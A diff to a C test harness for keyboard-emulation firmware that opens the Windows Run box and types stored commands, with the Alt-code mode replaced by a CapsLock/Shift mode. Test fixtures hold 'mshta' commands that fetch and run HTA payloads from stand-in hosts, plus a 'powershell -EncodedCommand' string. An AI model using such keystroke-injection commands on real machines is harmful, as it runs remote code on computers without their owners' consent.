@@ -25,12 +25,12 @@ static uint8_t prevUsage;
 static uint8_t lastMod;
 static uint8_t lastUsage;
 static uint8_t winRunCount;
-static uint8_t altActive;
-static uint8_t altHasDigit;
-static uint8_t altLeadZero;
-static uint32_t altCodeValue;
-static uint8_t altDigitCount;
-static uint8_t altNumLockViolation;
+static uint8_t capsToggleCount;
+static uint8_t altOrNumLockSeen;
+static uint8_t simultaneousModAndUsageChange;
+static uint8_t lowercaseWithShiftCount;
+static uint8_t uppercaseWithoutShiftCount;
+static uint8_t letterTypedWithoutCapsLock;
 
 #define MAX_LINES 8
 #define MAX_LINE_LEN 6000
@@ -103,13 +103,6 @@ static void commitLine(void)
     }
 }
 
-static int keypadUsageToDigit(uint8_t usage)
-{
-    if (usage == 0x62U) return 0;
-    if (usage >= 0x59U && usage <= 0x61U) return (int)(usage - 0x58U);
-    return -1;
-}
-
 static char decodeQwertyUsage(uint8_t usage, uint8_t shift, uint8_t capsLock)
 {
     if (usage >= 0x04U && usage <= 0x1DU) {
@@ -146,7 +139,6 @@ static char decodeQwertyUsage(uint8_t usage, uint8_t shift, uint8_t capsLock)
 static uint8_t processReport(uint8_t modifiers, uint8_t usage, uint8_t allowDuringUpdate)
 {
     uint8_t newlyPressed;
-    uint8_t altNow = (modifiers & KEY_MOD_LALT) ? 1U : 0U;
 
     if (!UsbConfig || (!allowDuringUpdate && hostSessionActive)) {
         return 0U;
@@ -155,6 +147,14 @@ static uint8_t processReport(uint8_t modifiers, uint8_t usage, uint8_t allowDuri
     /* Simulate 1 ms USB IN polling ACK latency. */
     hostTimeMs += 1U;
     hostReportCount++;
+
+    if (!allowDuringUpdate && modifiers != prevMod && usage != prevUsage) {
+        simultaneousModAndUsageChange = 1U;
+    }
+    if ((modifiers & (KEY_MOD_LALT | KEY_MOD_RALT)) || usage == 0x53U) {
+        altOrNumLockSeen = 1U;
+    }
+
     lastMod = modifiers;
     lastUsage = usage;
 
@@ -162,55 +162,29 @@ static uint8_t processReport(uint8_t modifiers, uint8_t usage, uint8_t allowDuri
         hostSessionActive = 1U;
     }
 
-    if (altNow && !altActive) {
-        altActive = 1U;
-        altHasDigit = 0U;
-        altLeadZero = 0U;
-        altCodeValue = 0U;
-        altDigitCount = 0U;
-    } else if (!altNow && altActive) {
-        if (altHasDigit) {
-            /* Windows ANSI Alt+0xxx emits byte (value & 0xFF). */
-            emitChar((uint8_t)(altCodeValue & 0xFFU));
-        }
-        altActive = 0U;
-        altHasDigit = 0U;
-        altLeadZero = 0U;
-        altCodeValue = 0U;
-        altDigitCount = 0U;
-    }
-
     newlyPressed = (usage != 0U && usage != prevUsage) ? usage : 0U;
     if (newlyPressed != 0U) {
         if ((modifiers & KEY_MOD_LGUI) && newlyPressed == 0x15U) {
             winRunCount++;
-        } else if (newlyPressed == 0x53U) {
-            hostLedStatus ^= 0x01U;
-            hostHasLed = 1U;
         } else if (newlyPressed == 0x39U) {
             hostLedStatus ^= 0x02U;
             hostHasLed = 1U;
+            capsToggleCount++;
         } else if (newlyPressed == 0x28U) {
             commitLine();
-        } else if (altNow) {
-            int digit = keypadUsageToDigit(newlyPressed);
-            if (digit >= 0) {
-                if (!(hostLedStatus & 0x01U)) {
-                    /* NumLock OFF turns keypad keys into navigation keys! */
-                    altNumLockViolation = 1U;
-                } else {
-                    if (!altHasDigit && digit == 0) {
-                        altLeadZero = 1U;
-                    }
-                    altHasDigit = 1U;
-                    altCodeValue = altCodeValue * 10U + (uint32_t)digit;
-                    altDigitCount++;
-                }
-            }
         } else {
             uint8_t shift = (modifiers & (KEY_MOD_LSHIFT | KEY_MOD_RSHIFT)) ? 1U : 0U;
             uint8_t caps = (hostLedStatus & 0x02U) ? 1U : 0U;
             char ch = decodeQwertyUsage(newlyPressed, shift, caps);
+            if (newlyPressed >= 0x04U && newlyPressed <= 0x1DU) {
+                if (!caps) {
+                    letterTypedWithoutCapsLock = 1U;
+                } else if (shift) {
+                    lowercaseWithShiftCount++;
+                } else {
+                    uppercaseWithoutShiftCount++;
+                }
+            }
             if (ch != 0) {
                 emitChar((uint8_t)ch);
             }
@@ -250,7 +224,7 @@ static uint16_t crc16Ccitt(const uint8_t *bytes, size_t length, uint16_t initial
     return crc;
 }
 
-static void writeRecord(uint8_t action, uint8_t format, uint8_t imeMode, const char *command)
+static void writeRecord(uint8_t action, uint8_t format, uint8_t reservedByte7, const char *command)
 {
     size_t len = command ? strlen(command) : 0U;
     uint16_t crc;
@@ -263,7 +237,7 @@ static void writeRecord(uint8_t action, uint8_t format, uint8_t imeMode, const c
     configSlot[4] = FW_RECORD_VERSION;
     configSlot[5] = action;
     configSlot[6] = format;
-    configSlot[7] = imeMode;
+    configSlot[7] = reservedByte7;
     configSlot[8] = (uint8_t)(len & 0xFFU);
     configSlot[9] = (uint8_t)((len >> 8) & 0xFFU);
     configSlot[10] = 0U;
@@ -296,18 +270,18 @@ static void resetSim(uint8_t initialLeds, uint8_t hasLed)
     lastMod = 0U;
     lastUsage = 0U;
     winRunCount = 0U;
-    altActive = 0U;
-    altHasDigit = 0U;
-    altLeadZero = 0U;
-    altCodeValue = 0U;
-    altDigitCount = 0U;
-    altNumLockViolation = 0U;
+    capsToggleCount = 0U;
+    altOrNumLockSeen = 0U;
+    simultaneousModAndUsageChange = 0U;
+    lowercaseWithShiftCount = 0U;
+    uppercaseWithoutShiftCount = 0U;
+    letterTypedWithoutCapsLock = 0U;
     memset(capturedLines, 0, sizeof(capturedLines));
     memset(capturedLineLen, 0, sizeof(capturedLineLen));
     capturedLineCount = 0U;
 }
 
-static void testAllPrintableAsciiAltCode(void)
+static void testAllPrintableAsciiCapsLockOffAndOn(void)
 {
     char payload[128];
     uint8_t c;
@@ -319,59 +293,51 @@ static void testAllPrintableAsciiAltCode(void)
     }
     payload[idx] = '\0';
 
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, FW_IME_MODE_ALT_CODE, payload);
-    resetSim(0x00U, 1U); /* NumLock initially OFF */
-    FirmwareActions_RunOnce();
-
-    check(winRunCount == 1U, "altCode all-ASCII opens Win+R once");
-    check(capturedLineCount == 1U, "altCode all-ASCII commits one line without spurious Enter from d/g");
-    check(strcmp(capturedLines[0], payload) == 0, "altCode round-trips all 95 printable ASCII chars including d-m (100-109)");
-    check(altNumLockViolation == 0U, "altCode always keeps NumLock ON while sending keypad digits");
-    check(hostLedStatus == 0x00U, "altCode restores NumLock OFF after completion");
-    check(lastMod == 0U && lastUsage == 0U, "altCode releases all keys at end");
-    msPerChar = (hostTimeMs - 1400U) / (uint32_t)idx;
-    check(msPerChar <= 28U, "altCode speed is <= 28 ms/char");
-}
-
-static void testAllPrintableAsciiCapsLockModes(void)
-{
-    char payload[128];
-    uint8_t c;
-    size_t idx = 0U;
-    uint32_t msPerChar;
-
-    for (c = 0x20U; c <= 0x7EU; c++) {
-        payload[idx++] = (char)c;
-    }
-    payload[idx] = '\0';
-
-    /* Initial CapsLock OFF */
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, FW_IME_MODE_CAPS_LOCK, payload);
+    /* Initial CapsLock OFF: turns CapsLock ON before typing, uses Shift for a-z, restores OFF */
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, 0U, payload);
     resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
-    check(capturedLineCount == 1U, "capsLock (init OFF) commits one line");
-    check(strcmp(capturedLines[0], payload) == 0, "capsLock (init OFF) round-trips all 95 printable ASCII chars");
-    check(hostLedStatus == 0x00U, "capsLock (init OFF) restores CapsLock OFF");
-    msPerChar = (hostTimeMs - 1600U) / (uint32_t)idx;
-    check(msPerChar <= 9U, "capsLock speed is <= 9 ms/char");
+    check(winRunCount == 1U, "capsLock init OFF opens Win+R once");
+    check(capturedLineCount == 1U, "capsLock init OFF commits one line");
+    check(strcmp(capturedLines[0], payload) == 0, "capsLock init OFF round-trips all 95 printable ASCII chars");
+    check(capsToggleCount == 2U, "capsLock init OFF toggles ON once before typing and OFF once after");
+    check(hostLedStatus == 0x00U, "capsLock init OFF restores CapsLock OFF");
+    check(altOrNumLockSeen == 0U, "no Alt-code or NumLock reports are ever sent");
+    check(simultaneousModAndUsageChange == 0U, "Shift transitions and key presses/releases never share a report");
+    check(letterTypedWithoutCapsLock == 0U, "every letter is typed while CapsLock is ON");
+    check(lowercaseWithShiftCount == 26U, "all 26 lowercase letters use Shift while CapsLock is ON");
+    check(uppercaseWithoutShiftCount == 26U, "all 26 uppercase letters use no Shift while CapsLock is ON");
+    check(lastMod == 0U && lastUsage == 0U, "all keys released at end");
+    msPerChar = (hostTimeMs - 1400U) / (uint32_t)idx;
+    check(msPerChar <= 14U, "keycode speed is <= 14 ms/char");
 
-    /* Initial CapsLock ON */
+    /* Initial CapsLock ON: never toggles CapsLock and leaves it ON */
     resetSim(0x02U, 1U);
     FirmwareActions_RunOnce();
-    check(capturedLineCount == 1U, "capsLock (init ON) commits one line");
-    check(strcmp(capturedLines[0], payload) == 0, "capsLock (init ON) round-trips all 95 printable ASCII chars");
-    check(hostLedStatus == 0x02U, "capsLock (init ON) restores CapsLock ON");
+    check(capturedLineCount == 1U, "capsLock init ON commits one line");
+    check(strcmp(capturedLines[0], payload) == 0, "capsLock init ON round-trips all 95 printable ASCII chars");
+    check(capsToggleCount == 0U, "capsLock init ON does not toggle CapsLock");
+    check(hostLedStatus == 0x02U, "capsLock init ON preserves CapsLock ON");
+    check(simultaneousModAndUsageChange == 0U, "capsLock init ON never changes mod and usage together");
 }
 
-static void testDefaultUrlAndInvalidFallback(void)
+static void testDefaultUrlLegacyByte7AndFallback(void)
 {
-    writeRecord(FW_ACTION_URL, FW_FORMAT_URL, FW_IME_MODE_ALT_CODE, "");
-    resetSim(0x01U, 1U); /* NumLock initially ON */
+    writeRecord(FW_ACTION_URL, FW_FORMAT_URL, 0U, "");
+    resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
     check(winRunCount == 1U, "default URL opens Win+R");
     check(capturedLineCount == 1U, "default URL submits one line");
-    check(strcmp(capturedLines[0], FW_DEFAULT_URL) == 0, "default URL matches https://tiku.zelly.cn intact");
-    check(hostLedStatus == 0x01U, "default URL preserves NumLock ON");
+    check(strcmp(capturedLines[0], FW_DEFAULT_URL) == 0, "default URL matches https://tiku.zelly.cn");
+    check(hostLedStatus == 0x00U, "default URL restores CapsLock OFF");
+
+    /* Legacy record with byte 7 == 1 still parses cleanly */
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, 1U, "mshta https://legacy.example.test/payload.hta");
+    resetSim(0x00U, 1U);
+    FirmwareActions_RunOnce();
+    check(capturedLineCount == 1U &&
+          strcmp(capturedLines[0], "mshta https://legacy.example.test/payload.hta") == 0,
+          "legacy record with byte 7 == 1 remains valid");
 
     /* Corrupt CRC -> falls back safely to default URL */
     configSlot[12] ^= 0xFFU;
@@ -387,15 +353,13 @@ static void testHtaShortAndLong(void)
     char longHta[360];
     size_t pos;
 
-    /* Short HTA (<= 255): straight in Win+R */
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, FW_IME_MODE_ALT_CODE, shortHta);
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, 0U, shortHta);
     resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
     check(winRunCount == 1U, "short HTA opens Win+R once");
     check(capturedLineCount == 1U, "short HTA runs directly in Win+R without cmd/powershell");
-    check(strcmp(capturedLines[0], shortHta) == 0, "short HTA preserves every character including m/s/h/d/e/f/g/i/j/k/l");
+    check(strcmp(capturedLines[0], shortHta) == 0, "short HTA preserves every character");
 
-    /* Long HTA (> 255): Win+R -> cmd -> full mshta command */
     strcpy(longHta, "mshta https://fixture.example.test/");
     pos = strlen(longHta);
     while (pos < 300U) {
@@ -405,12 +369,13 @@ static void testHtaShortAndLong(void)
     strcpy(longHta + pos, "/payload.hta");
     check(strlen(longHta) > FW_RUN_COMMAND_LIMIT, "long HTA test fixture exceeds 255 bytes");
 
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, FW_IME_MODE_ALT_CODE, longHta);
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, 0U, longHta);
     resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
     check(capturedLineCount == 2U, "long HTA opens cmd then runs mshta command");
     check(strcmp(capturedLines[0], "cmd") == 0, "long HTA launches cmd in Win+R");
     check(strcmp(capturedLines[1], longHta) == 0, "long HTA types full mshta URL into cmd");
+    check(capsToggleCount == 2U, "long HTA keeps CapsLock ON across Run box and cmd without extra toggles");
 }
 
 static void testPs1ShortAndLong(void)
@@ -421,14 +386,12 @@ static void testPs1ShortAndLong(void)
     size_t pos;
     size_t i;
 
-    /* Short PS1 (<= 255): straight in Win+R */
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, FW_IME_MODE_ALT_CODE, shortPs1);
-    resetSim(0x01U, 1U);
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, 0U, shortPs1);
+    resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
     check(capturedLineCount == 1U, "short PS1 runs directly in Win+R");
     check(strcmp(capturedLines[0], shortPs1) == 0, "short PS1 types complete command intact");
 
-    /* Long PS1 (> 255): unified cmd host (not nested powershell) */
     strcpy(longPs1, "powershell -EncodedCommand ");
     pos = strlen(longPs1);
     for (i = 0U; i < 380U; i++) {
@@ -438,39 +401,32 @@ static void testPs1ShortAndLong(void)
     longPs1[pos++] = '=';
     longPs1[pos] = '\0';
 
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, FW_IME_MODE_ALT_CODE, longPs1);
-    resetSim(0x01U, 1U);
-    FirmwareActions_RunOnce();
-    check(capturedLineCount == 2U, "long PS1 (altCode) opens cmd then runs command");
-    check(strcmp(capturedLines[0], "cmd") == 0, "long PS1 (altCode) launches cmd instead of nested powershell");
-    check(strcmp(capturedLines[1], longPs1) == 0, "long PS1 (altCode) types complete EncodedCommand intact");
-
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, FW_IME_MODE_CAPS_LOCK, longPs1);
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_PS1, 0U, longPs1);
     resetSim(0x00U, 1U);
     FirmwareActions_RunOnce();
-    check(capturedLineCount == 2U, "long PS1 (capsLock) opens cmd then runs command");
-    check(strcmp(capturedLines[0], "cmd") == 0, "long PS1 (capsLock) launches cmd");
-    check(strcmp(capturedLines[1], longPs1) == 0, "long PS1 (capsLock) types complete EncodedCommand intact");
+    check(capturedLineCount == 2U, "long PS1 opens cmd then runs command");
+    check(strcmp(capturedLines[0], "cmd") == 0, "long PS1 launches cmd instead of nested powershell");
+    check(strcmp(capturedLines[1], longPs1) == 0, "long PS1 types complete EncodedCommand intact");
+    check(simultaneousModAndUsageChange == 0U, "long PS1 never changes Shift and key usage together");
 }
 
 static void testWebHidAbortReleasesAllKeys(void)
 {
     const char *cmd = "mshta https://fixture.example.test/payload.hta";
-    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, FW_IME_MODE_ALT_CODE, cmd);
-    resetSim(0x01U, 1U);
-    abortAfterReports = 25U; /* Interrupt mid-Alt-code while Left Alt may be held */
+    writeRecord(FW_ACTION_SCRIPT, FW_FORMAT_HTA, 0U, cmd);
+    resetSim(0x00U, 1U);
+    abortAfterReports = 18U; /* Interrupt mid-typing while Shift may be held */
     FirmwareActions_RunOnce();
 
     check(capturedLineCount == 0U, "WebHID update session aborts typing before Enter");
-    check(lastMod == 0U && lastUsage == 0U, "WebHID abort sends releaseAll so Alt/Shift never stick");
+    check(lastMod == 0U && lastUsage == 0U, "WebHID abort sends releaseAll so Shift never sticks");
     check(hostTickCount > 0U, "FirmwareUpdateHid_Tick is serviced while typing");
 }
 
 int main(void)
 {
-    testAllPrintableAsciiAltCode();
-    testAllPrintableAsciiCapsLockModes();
-    testDefaultUrlAndInvalidFallback();
+    testAllPrintableAsciiCapsLockOffAndOn();
+    testDefaultUrlLegacyByte7AndFallback();
     testHtaShortAndLong();
     testPs1ShortAndLong();
     testWebHidAbortReleasesAllKeys();
